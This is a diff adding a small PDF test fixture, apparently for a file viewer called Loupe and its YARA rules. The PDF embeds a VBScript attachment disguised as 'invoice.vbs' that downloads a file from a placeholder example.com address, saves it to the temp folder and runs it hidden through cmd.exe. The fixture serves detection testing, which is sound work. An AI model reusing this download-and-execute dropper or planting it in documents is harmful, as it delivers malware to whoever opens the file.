@@ -1,0 +1,75 @@
+%PDF-1.7
+%‚„œ”
+1 0 obj
+<< /Type /Catalog /Pages 2 0 R /Names << /EmbeddedFiles 6 0 R >> >>
+endobj
+2 0 obj
+<< /Type /Pages /Kids [3 0 R] /Count 1 >>
+endobj
+3 0 obj
+<< /Type /Page /Parent 2 0 R /MediaBox [0 0 300 120] /Contents 4 0 R /Resources << /Font << /F1 << /Type /Font /Subtype /Type1 /BaseFont /Helvetica >> >> >> >>
+endobj
+4 0 obj
+<< /Length 63 >>
+stream
+BT /F1 12 Tf 20 60 Td (Loupe sample - see the attachment) Tj ET
+endstream
+endobj
+5 0 obj
+<< /Type /EmbeddedFile /Length 918 >>
+stream
+' Loupe sample VBScript ‚Äî demonstrates common suspicious patterns for renderer + YARA testing.
+' Safe to view: NOT executed by Loupe; displayed as source only.
+
+Option Explicit
+
+Dim objShell, objFSO, strTempPath, strUrl
+Set objShell = CreateObject("WScript.Shell")
+Set objFSO = CreateObject("Scripting.FileSystemObject")
+
+strTempPath = objShell.ExpandEnvironmentStrings("%TEMP%") & "\loupe-sample.txt"
+strUrl = "http://example.com/loupe-payload.txt"
+
+' Suspicious pattern 1: download via XMLHTTP
+Dim http
+Set http = CreateObject("MSXML2.XMLHTTP")
+http.Open "GET", strUrl, False
+http.Send
+
+' Suspicious pattern 2: write to disk via ADODB.Stream
+Dim stream
+Set stream = CreateObject("ADODB.Stream")
+stream.Open
+stream.Type = 1
+stream.Write http.ResponseBody
+stream.SaveToFile strTempPath, 2
+stream.Close
+
+' Suspicious pattern 3: execute via Shell.Run
+objShell.Run "cmd.exe /c " & strTempPath, 0, False
+
+WScript.Quit 0
+
+endstream
+endobj
+6 0 obj
+<< /Names [(invoice.vbs) 7 0 R] >>
+endobj
+7 0 obj
+<< /Type /Filespec /F (invoice.vbs) /UF (invoice.vbs) /EF << /F 5 0 R >> >>
+endobj
+xref
+0 8
+0000000000 65535 f 
+0000000015 00000 n 
+0000000098 00000 n 
+0000000155 00000 n 
+0000000330 00000 n 
+0000000443 00000 n 
+0000001432 00000 n 
+0000001482 00000 n 
+trailer
+<< /Size 8 /Root 1 0 R >>
+startxref
+1573
+%%EOF
